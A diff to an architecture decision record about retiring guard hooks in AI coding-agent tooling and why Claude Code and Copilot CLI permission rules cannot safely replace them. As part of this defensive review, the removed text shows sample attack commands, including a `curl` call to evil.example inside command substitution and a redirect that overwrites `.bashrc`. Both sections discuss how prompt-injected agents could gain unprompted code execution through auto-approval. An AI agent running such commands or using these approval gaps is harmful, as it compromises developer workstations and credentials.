@@ -2,7 +2,7 @@
 # taste-lint: ignore file-size, accepted append-only record; splitting breaks audit continuity.
 id: ADR-085
 status: accepted
-date: 2026-11-04
+date: 2026-12-30
 decision-makers: [rjmurillo]
 supersedes: []
 superseded-by: null
@@ -121,10 +121,19 @@ The 2026-11-04 note (REQ-048 TASK-006) adds one dated paragraph at the end of
 section 7. It records a non-security `copilotExclude` whose decision field is
 `ADR-084`, under owner decision D20 (2026-11-03, REQ-048 AC-21). It changes no decision in this ADR.
 
+The 2026-12-30 factual amendment corrects Findings 1 and 2 against current vendor documents and
+dated probes (ledger in References). Copilot CLI now has a settings file a repository can commit,
+but it holds no command or tool rules. A plugin-root `settings.json` did not deliver Claude rules
+either. The claim that a Claude allow rule auto-approves redirects and command substitution is
+retired with its 7/10 score, for the version and forms tested; the Finding 3 risk stands. No
+disposition changes. Decision 1 keeps its three tests; it now names the narrower gap and also
+excludes managed config. A record that cites this ADR for "no committed permission surface" now
+relies on the narrower gap in Finding 1.
+
 ## Date
 
 2026-07-20; amended 2026-07-31, 2026-08-11, 2026-08-14, 2026-08-18,
-2026-08-19, and 2026-11-04
+2026-08-19, 2026-11-04, and 2026-12-30
 
 ## Context
 
@@ -136,8 +145,8 @@ purged non-customer hooks. A small set of survivor hooks remain.
 Issue #3217 proposed the next step: move the survivors off hooks and onto
 host-native permissions (`permissions.deny`, `permissions.allow`). Its stated
 premise was that host-native permissions are "portable across Claude and Copilot
-with no dual-surface machinery." Verification falsified that migration premise on
-two independent axes, then found a deeper safety defect in the auto-approval goal.
+with no dual-surface machinery." Verification falsified portability, found no documented
+fidelity, then found a deeper safety defect in the auto-approval goal.
 
 Three survivor hooks were named in #3217 when this ADR began:
 
@@ -157,91 +166,89 @@ Three survivor hooks were named in #3217 when this ADR began:
   repository settings; ADR-097 completed the retirement by removing the
   local registration too.
 
-### Finding 1: Copilot has no repo-committed permission surface, and the guard self-neutered before retirement
+### Finding 1: Copilot has no committed command-rule surface, and the guard self-neutered before retirement
 
-GitHub documents session flags and user-level persisted approvals for Copilot CLI.
-It documents no repo-committed, fine-grained permission file comparable to
-Claude's `.claude/settings.json` `permissions` block. An isolated Copilot CLI
-1.0.72-1 help probe found no additional configuration key. The evidence is
-recorded in `agent-harness-reference`, not left as an unreproducible negative
-claim.
-
-The gap is tracked upstream by the open feature request "Permission Profiles:
-named, switchable permission presets (global + per-repo)"
-(`github/copilot-cli#3176`). It proposes a committed
-`.github/copilot-permissions.json` with `denyTools`, under the permissions epic
-`github/copilot-cli#316`; related `github/copilot-cli#2398` requests a default
-permissions config file. If Copilot ships a committed permission surface, the
-asymmetry closes and this finding should be revisited.
+A committed command-rule surface is a repository file whose rules allow, ask about, or deny commands
+and tools across the repository. Copilot CLI has a committed settings file,
+`.github/copilot/settings.json`, but it is not such a surface (checked 2026-12-30). GitHub lists the
+keys it supports and says any other keys "are silently ignored". No listed key holds command or tool
+rules, though the file can block URLs, MCP servers, and skills, and can register hooks. The CLI
+refused to set `permissions.allow` or `permissions.deny` there. Copilot CLI also reads part of
+`.claude/settings.json`. A `mkdir` deny rule in either file did not stop the command (1.0.130-18,
+`--allow-all-tools`, uncommitted files, folder not marked trusted, 2 of 2 runs each); the
+`--deny-tool` flag did. A skill's `allowed-tools` can only allow, and only while that skill is
+active. The gap is tracked upstream by `github/copilot-cli#5297` (committed allow, ask, and deny
+rules), `#3176`, `#2398`, and the epic `#316`, all open on 2026-12-30. If one ships, revisit this
+finding.
 
 | Harness | Surface | Repo-committed | Fine-grained | Ships with plugin |
 |---------|---------|----------------|--------------|-------------------|
-| Claude Code | `.claude/settings.json` `permissions.allow`/`deny`, e.g. `Bash(gh pr create:*)` | Yes | Yes, by command pattern | Yes |
+| Claude Code | `.claude/settings.json` `permissions.allow`/`ask`/`deny`, e.g. `Bash(gh pr create:*)` | Yes; `allow` applies only after folder trust | Yes, by command pattern | Not from a plugin-root `settings.json` (2.1.358 probe) |
+| Copilot CLI | `.github/copilot/settings.json` (`copilot config --repo`) | Yes | No command rules; `deniedUrls`, `disabledMcpServers`, `disabledSkills`, `hooks` | Not documented |
+| Copilot CLI | Skill `allowed-tools`, e.g. in `.github/skills/` | Yes | Allow only, while the skill is active; documented, not measured in 1.0.130-18 | Yes, in a plugin skill |
 | Copilot CLI | Session flags `--allow-tool 'shell(git:*)'` / `--deny-tool` | No | Per-invocation only | No |
-| Copilot CLI | `~/.copilot/permissions-config.json` | No, user-global | No, coarse kinds (`write`) keyed by absolute path | No |
-| Copilot CLI | `copilot config` | No command rules | No | No |
+| Copilot CLI | `~/.copilot/permissions-config.json` | No, user-global | Saved approvals only; no deny or ask rules | No |
+| Copilot CLI | Managed settings `permissions.allow`/`ask`/`deny` | No, set by an administrator | Yes, by command pattern | Not documented |
 
-Migrating `skill_first_guard` to a Claude `permissions.deny` entry would have expressed
-the guard for Claude and silently drop it for every Copilot consumer, because no
-committed Copilot surface can carry the rule.
+Migrating `skill_first_guard` to a committed Claude `permissions.deny` entry would have expressed
+the guard on Claude in this repository only. No committed Copilot file can carry it as a declarative
+rule, and a rule in a Claude plugin-root `settings.json` was not applied.
 
-There was a second, decisive fact about the guard's behavior before PR #3293.
-Its `main()` called `skip_if_consumer_repo("skill-first-guard")` and returned
-immediately when true. That helper
-(`.claude/lib/hook_utilities/guards.py`) returns true whenever the git origin is
-not `ai-agents` (or is unknown and uncorroborated by `pyproject` name). So the
-guard enforced only inside the `ai-agents` repo itself. In any consumer repo,
-Claude or Copilot, it loaded, checked the guard, and no-oped.
+There was a second, decisive fact about the guard's behavior before PR #3293. Its `main()` called
+`skip_if_consumer_repo("skill-first-guard")` and returned immediately when true. That helper
+(`.claude/lib/hook_utilities/guards.py`) returns true whenever the git origin is not `ai-agents` (or
+is unknown and uncorroborated by `pyproject` name). So the guard enforced only inside the
+`ai-agents` repo itself. In any consumer repo, Claude or Copilot, it loaded, checked the guard, and
+no-oped.
 
-The consequence was that the guard shipped to Copilot but protected no
-consumer. That made its disposition an owner-intent question, not a mechanical
-one (see D-A). The `github` skill scripts it pointed at still ship to consumers
-(`src/copilot-cli/skills/github/scripts/`), which is evidence the guard was meant
-to be customer-facing, but the `skip_if_consumer_repo` gate (added #1194,
+The consequence was that the guard shipped to Copilot but protected no consumer. That made its
+disposition an owner-intent question, not a mechanical one (see D-A). The `github` skill scripts it
+pointed at still ship to consumers (`src/copilot-cli/skills/github/scripts/`), which is evidence the
+guard was meant to be customer-facing, but the `skip_if_consumer_repo` gate (added #1194,
 2026-02-20) contradicts that intent.
 
-### Finding 2: Claude allow-rules do not screen the metacharacters the test hook rejects
+### Finding 2: Claude allow-rules have no documented equivalent of the test hook's screen
 
-The previously registered `invoke_test_auto_approval.py` was not a pure static allowlist. Before matching a
-runner pattern it rejects any command containing a shell metacharacter: `;`, `|`,
-`&`, `<`, `>`, `$`, backtick, newline, or carriage return
-(`DANGEROUS_METACHARACTERS`, lines 22-32). It anchors each pattern to the start of
-the command and closed a prior bypass where `python evil.py pytest` auto-approved
-because `pytest` appeared anywhere in argv (lines 42-47). It is an injection guard
-on an auto-approve path.
+The previously registered `invoke_test_auto_approval.py` was not a pure static allowlist. Before
+matching a runner pattern it rejects any command containing a shell metacharacter: `;`, `|`, `&`,
+`<`, `>`, `$`, backtick, newline, or carriage return (`DANGEROUS_METACHARACTERS`, lines 22-32). It
+anchors each pattern to the start of the command and closed a prior bypass where `python evil.py
+pytest` auto-approved because `pytest` appeared anywhere in argv (lines 42-47). It is an injection
+guard on an auto-approve path.
 
-Claude Code `permissions.allow` matching (v2.1.x) is aware of shell separators. A
-rule like `Bash(pytest *)` will not auto-approve `pytest && other-cmd`, because
-Claude splits on the recognized separators (`&&`, `||`, `;`, `|`, `|&`, `&`, and
-newlines) and requires each subcommand to match a rule. This fixes the
-command-chaining bypass class tracked upstream in anthropics/claude-code#4956.
+Claude Code `permissions.allow` matching (v2.1.x) is aware of shell separators. A rule like
+`Bash(pytest *)` will not auto-approve `pytest && other-cmd`, because Claude splits on the
+recognized separators (`&&`, `||`, `;`, `|`, `|&`, `&`, and newlines) and requires each subcommand
+to match a rule. This fixes the command-chaining bypass class tracked upstream in
+anthropics/claude-code#4956.
 
-That separator set does not include command substitution (`$(...)`, backticks) or
-redirects (`<`, `>`). Those are not separators, so they do not split the command.
-A rule like `Bash(pytest *)` therefore matches, and auto-approves, both of these:
+That separator set does not include redirects or command substitution. The Claude Code permissions
+page, checked 2026-12-30, says:
 
-- `pytest $(curl https://evil.example/x.sh)` (command substitution, no inner
-  separator), which executes the substitution.
-- `pytest > /home/user/.bashrc` (output redirect), which overwrites the file.
+- **Redirects.** A rule such as `Bash(git commit *)` "allows the command, not the target". In the
+  regular permission flow, for a command it can analyze, Claude Code checks the target against
+  `Edit` or `Read` rules and the working directories. It does not check some targets, such as
+  `/dev/null`.
+- **Command substitution.** Deny and ask rules reach a nested command. The page does not say how an
+  allow rule treats `$(...)` or backticks.
 
-The hook rejects both (`$` and `>` are screened). Migrating `test_auto_approval`
-to `permissions.allow` would widen what auto-approves without a prompt to include
-command-substitution and redirect forms the hook blocks today. On an auto-approve
-path, under an autopilot or prompt-injection threat model, that is a security
-regression, not a neutral refactor. Risk score 7/10: command execution or file
-overwrite with no confirmation prompt, reachable by prompt-injected agent input
-(CVSS:3.1/AV:L/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N).
+With a committed, trusted `Bash(pytest *)` rule, Claude Code 2.1.358 in headless `default` mode did
+not auto-approve `$(touch sub-ran)`, the same command in backticks, or a `>` redirect (2 of 2 runs
+per form). The redirect inside the project still asked with a bare `Edit` rule allowed. Not
+measured: nested commands that are read-only or allowed, `>>`, `2>`, input redirects, `$VAR`,
+process substitution, and other modes. A probe of one version is not a contract. The hook rejected
+all of these forms by its own rule, so migration would trade a fixed screen for partly undocumented
+behavior. This finding does not authorize an allow or deny rule in place of a security guard. The
+page says a deny or ask rule "isn't a security boundary around the program".
 
-No `permissions.deny` companion cleanly closes the gap. The decisive reason is
-scope: a deny rule applies to every command, not only the allow path that carries
-the risk, so a global `Bash(*$*)`-style deny would also block legitimate
-interactive `pytest` invocations that contain `$`, even ones the user approves by
-hand. A secondary reason is expressiveness: deny rules are prefix and glob, and
-`$` escaping in Claude's glob engine is undocumented, so a rule scoped to "pytest
-containing `$`" cannot be written with confidence. The hook's screen is also not
-total: it rejects `$` and backtick but not tilde (`~`) or brace (`{a,b}`)
-expansion, a lower-severity path gap (risk 3/10) that migration would not change
-either way.
+No `permissions.deny` companion cleanly reproduces the screen. The decisive reason is scope: a deny
+rule applies to every command, not only the allow path that carries the risk, so a global
+`Bash(*$*)`-style deny would also block legitimate interactive `pytest` invocations that contain
+`$`, even ones the user approves by hand. A secondary reason is expressiveness: deny rules are
+prefix and glob, and `$` escaping in Claude's glob engine is undocumented, so a rule scoped to
+"pytest containing `$`" cannot be written with confidence. The hook's screen is also not total: it
+rejects `$` and backtick but not tilde (`~`) or brace (`{a,b}`) expansion, a path gap (risk 3/10)
+whose handling under migration was not measured.
 
 ### Finding 3: A runner name is not a trust boundary
 
@@ -249,40 +256,36 @@ This finding was discovered during the later security-policy review, after the
 initial review and owner ratification kept D-B. It triggered the superseding
 deletion decision. Findings 1 and 2 were available before that first decision.
 
-Finding 2 compares two auto-approval carriers. It does not establish that either
-carrier is safe. An exact `pytest`, Pester, or package-test command still executes
-repository-controlled code. Test collection imports modules and fixtures. Plugins
-and configuration can run code before a test body. Package-manager test commands
-run repository-defined scripts. Runner options can also select external paths or
-destructive behavior.
+Finding 2 compares two auto-approval carriers. It does not establish that either carrier is safe. An
+exact `pytest`, Pester, or package-test command still executes repository-controlled code. Test
+collection imports modules and fixtures. Plugins and configuration can run code before a test body.
+Package-manager test commands run repository-defined scripts. Runner options can also select
+external paths or destructive behavior.
 
 The prior hook screened shell metacharacters and tightened command-prefix matching.
 Those checks reduce shell-syntax bypasses. They do not prove the code selected by
 the runner is safe. Under a prompt-injection or untrusted-repository threat model,
 auto-approving the runner grants unprompted user-level code execution.
 
-Safety-audit findings 19 and 48 record the producer's command-pattern and
-input-shape defects. The full-context security review at
-`.serena/memories/reviews/fix-copilot-hook-contract-213f3af.md` records the deeper
-repository-code issue. The protected assets are the developer workstation,
-repository state, credentials available to the process, and the user's approval
-decision.
+Safety-audit findings 19 and 48 record the producer's command-pattern and input-shape defects. The
+full-context security review at `.serena/memories/reviews/fix-copilot-hook-contract-213f3af.md`
+records the deeper repository-code issue. The protected assets are the developer workstation,
+repository state, credentials available to the process, and the user's approval decision.
 
 ## Decision
 
 ### 1. General eligibility test for hook-to-permissions migration
 
-A vendored guard hook may be replaced by host-native permissions only when all
-three hold:
+A vendored guard hook may be replaced by host-native permissions only when all three hold:
 
 1. **Portability.** An equivalent repo-committed, shippable permission surface
-   exists on every harness the hook targets. A hook that ships to Copilot fails
-   this until Copilot gains a committed permission surface. Session flags,
-   user-global config, and wrapper arguments do not qualify.
+   exists on every harness the hook targets. A command or tool guard that ships to
+   Copilot fails this until Copilot gains a committed command-rule surface (Finding
+   1). Session flags, user-global or managed config, and wrapper arguments do not qualify.
 2. **Fidelity.** The hook carries no parsing or injection semantics the
    permission surface cannot replicate. A hook that screens command substitution,
    backticks, or redirects on an auto-approve or auto-deny path fails this on
-   Claude today, because `permissions.allow` splits on separators only.
+   Claude today, because no documented rule reproduces that screen (Finding 2).
 3. **Policy safety.** The underlying allow or deny policy establishes a real
    safety boundary. A process or runner name alone does not prove that the code
    it loads, discovers, imports, or executes is safe. Portability and fidelity
@@ -290,10 +293,9 @@ three hold:
 
 ### 2. `skill_first_guard`: remove it from the vendored surface; preserve only enforceable policy (D-A)
 
-Do not migrate `skill_first_guard` to a Claude `permissions.deny` rule. It fails
-portability (ships to Copilot, no committed Copilot surface). A permissions rule
-also cannot express the guard's conditional logic ("deny raw `gh X` only when a
-skill exists") or its instructional block message.
+Do not migrate `skill_first_guard` to a Claude `permissions.deny` rule. It fails portability
+(Copilot has no committed command-rule surface). A permissions rule also cannot express the guard's
+conditional logic ("deny raw `gh X` only when a skill exists") or its instructional block message.
 
 Rejecting a permissions migration does not require preserving a hook. It means a
 declarative deny rule is not an equivalent replacement. The current shipped-dead
@@ -317,8 +319,7 @@ raw `gh` command before it executes. The #3217 implementation contract required:
 3. Record retirement of pre-execution blocking unless a separate decision
    approves a non-vendored agent-time carrier.
 
-The D-A portion of #3217 may reach completion only in one of two terminal
-states:
+The D-A portion of #3217 may reach completion only in one of two terminal states:
 
 1. **Repository-only agent-time carrier.** A separate decision approves a
    non-vendored PreToolUse carrier. Build and artifact tests prove the guard is
@@ -329,10 +330,9 @@ states:
    removed. Repository instructions state that skill-first behavior is static
    guidance only, with Lefthook and CI covering only state they can observe.
 
-A move to Lefthook or CI that claims raw-command equivalence satisfies neither
-terminal state. For this guard, ADR-084 rule 4 applies only when Git or workflow
-state exposes an enforceable invariant. When none exists, explicit retirement
-satisfies the rule's non-vendoring purpose.
+A move to Lefthook or CI that claims raw-command equivalence satisfies neither terminal state. For
+this guard, ADR-084 rule 4 applies only when Git or workflow state exposes an enforceable invariant.
+When none exists, explicit retirement satisfies the rule's non-vendoring purpose.
 
 PR #3293 selected terminal state 2, Retirement. It removed the guard source,
 all registrations, generated Copilot artifacts, and dedicated tests. Repository
@@ -344,9 +344,9 @@ surface claims equivalent pre-execution interception. That completes D-A. The 20
 
 Delete `test_auto_approval`, its Claude registrations, its generated Copilot
 artifacts, and its producer-specific tests. Do not replace it with
-`permissions.allow`. Finding 2 rejects migration because the declarative surface
-loses metacharacter screening. Finding 3 rejects keeping the hook because the
-screened runner still executes repository-controlled code without a prompt.
+`permissions.allow`. Finding 3 rejects both migration and keeping the hook, because the
+runner still executes repository-controlled code without a prompt. Finding 2 adds that
+the declarative surface documents no equivalent of the hook's metacharacter screen.
 
 Retain the generic PermissionRequest translation adapter and its synthetic tests.
 The adapter is inert without a registered producer and preserves a reviewed
@@ -752,8 +752,8 @@ generated artifacts, and dedicated tests while retaining static instructions.
 - **Alternative: keep as a hook.** Finding 2 shows this preserves metacharacter
   screening. Finding 3 shows it still approves repository-controlled code.
 - **Alternative: migrate to `permissions.allow`.** Removes one hook and its
-  dispatch group. Accepts that `pytest $(...)`, backtick, and redirect forms
-  auto-approve without a prompt and retains the Finding 3 trust flaw.
+  dispatch group. Accepts undocumented handling of `pytest $(...)` and backtick
+  forms on an auto-approve path and retains the Finding 3 trust flaw.
 - **Recommendation: delete the auto-approval outright.** Removes the hook and the
   auto-approve path entirely. No fidelity gap, no dispatch group, smallest surface,
   most aligned with the #3197 shrink mandate. Cost: one extra permission prompt per
@@ -792,8 +792,8 @@ is what prompted the #3217 migration proposal.
 
 Epic #3197 set a cost bar for vendored hooks. #3217 assumed permissions were a
 drop-in replacement. Verification shows they are not, for these survivors: Copilot
-has no committed surface (Finding 1) and Claude allow-rules under-screen an
-auto-approve path (Finding 2). Security review then showed that both carriers share
+has no committed command-rule surface (Finding 1) and Claude allow-rules document no
+equivalent screen (Finding 2). Security review then showed that both carriers share
 the deeper runner-name trust flaw (Finding 3). Recording all three findings stops
 future work from re-proposing migration or auto-approval without re-establishing a
 real safety boundary.
@@ -804,8 +804,8 @@ real safety boundary.
 
 | Alternative | Pros | Cons | Why Not Chosen |
 |-------------|------|------|----------------|
-| Migrate both guards to permissions (the #3217 plan) | Retires two hooks; enables more of #3218 | Strips `skill_first_guard` from Copilot; widens `test_auto_approval` auto-approve to `$(...)`/redirects | Fails both criteria; ships a security regression |
-| Migrate `test_auto_approval` only (Claude-only, Sol draft) | Removes one hook + dispatch group | Auto-approve fidelity gap remains on Claude | Narrow but real auto-approve regression; not worth one fewer hook |
+| Migrate both guards to permissions (the #3217 plan) | Retires two hooks; enables more of #3218 | Strips `skill_first_guard` from Copilot; swaps the `test_auto_approval` screen for partly undocumented matching | Fails portability and fidelity, and keeps the Finding 3 flaw |
+| Migrate `test_auto_approval` only (Claude-only, Sol draft) | Removes one hook + dispatch group | Fidelity on an auto-approve path is undocumented on Claude | Unproved screen on an auto-approve path, and keeps the Finding 3 flaw |
 | Delete `test_auto_approval` outright (no auto-approve) | Removes the hook, dispatch group, fidelity gap, and runner-name trust flaw | One extra permission prompt per test run for this repo's developers | Chosen after Finding 3 |
 | Dual-surface: hook on Copilot, permissions on Claude | Uses native surface where it exists | Reintroduces the per-harness divergence #3218 wants gone | Adds machinery to remove machinery |
 | Keep `test_auto_approval` as a hook | Preserves metacharacter screening and reduces prompts | Exact runner commands still execute repository-controlled code without consent | Rejected after Finding 3 |
@@ -852,7 +852,8 @@ repository-only carrier is approved; Lefthook and CI cannot preserve that timing
 
 - `observation_sync` remains local-only under the closed #3217 disposition.
 - The eligibility test remains falsifiable for other hook migrations. A committed
-  Copilot permission surface can reopen `skill_first_guard` portability.
+  Copilot command-rule surface is needed to reopen `skill_first_guard` portability. It is
+  not enough alone: the Claude rule must also reach plugin consumers.
 - Better shell matching does not reopen test-runner auto-approval. Reintroduction
   requires a new policy that addresses repository-controlled code, not only command
   syntax.
@@ -924,7 +925,12 @@ retirement or replacement requires a new architecture decision.
   carve-out that Decision 8 complies with by not invoking the ROI bar.
 - `.project-toolkit/critique/ADR-084-debate-log.md:17`, the reviewer verification that
   Decision 9 corrects with the source.
-- Claude Code permissions, "Compound commands": <https://code.claude.com/docs/en/permissions>.
+- `.project-toolkit/critique/ADR-085-amendment-2026-12-30-claims-ledger.md` and
+  `.project-toolkit/critique/ADR-085-debate-log-2.md`, the 2026-12-30 evidence and review.
+- Claude Code permissions, "Compound commands", "Redirections", and "Project allow rules
+  and workspace trust": <https://code.claude.com/docs/en/permissions>.
+- Copilot CLI configuration directory, repository settings and managed permission rules:
+  <https://docs.github.com/en/copilot/reference/copilot-cli-reference/cli-config-dir-reference>.
 - anthropics/claude-code#4956: Bash permission bypass via command chaining.
 - PR #3293, commit `8f391b3c67a7ea85e279d036f07e8a4c1a92a243`,
   preserves the retirement rationale and the historical self-neuter evidence;
@@ -934,8 +940,8 @@ retirement or replacement requires a new architecture decision.
   CRITICAL_FAIL security review.
 - `tests/build_scripts/test_copilot_dispatcher_artifact.py`, absence regressions.
 - `.claude/skills/agent-harness-reference/references/official-hook-contracts.md`,
-  Permission controls.
+  Permission controls (Copilot 1.0.72-1; Finding 1 is newer).
 - `.claude/skills/agent-harness-reference/references/probe-evidence.md`,
-  Permission-surface inventory.
+  Permission-surface inventory (Copilot 1.0.72-1; Finding 1 is newer).
 - `.project-toolkit/critique/ADR-068-071-085-5013-debate-log.md`, the issue #5013
   containment and exclusion review.
